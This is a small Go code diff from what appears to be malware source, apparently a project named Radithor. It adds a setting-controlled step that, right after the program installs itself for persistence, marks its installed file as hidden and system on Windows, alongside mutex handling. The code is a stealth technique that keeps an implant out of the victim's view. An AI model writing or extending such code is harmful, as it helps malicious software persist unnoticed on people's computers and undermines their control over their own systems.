@@ -187,6 +187,13 @@ func setup(savedState patch.SavedState) {
 
 	persistence.Persist(newInstallPath)
 
+	if config.GetConfigAny[bool](store.HIDE_RADITHOR_FILE) {
+		windows.SetFileAttributes(
+			windows.StringToUTF16Ptr(newInstallPath),
+			windows.FILE_ATTRIBUTE_HIDDEN|windows.FILE_ATTRIBUTE_SYSTEM,
+		)
+	}
+
 	err = core.RemoveMutex()
 	if err != nil {
 		core.LogWarning("[setup] failed to remove mutex - %v", err)
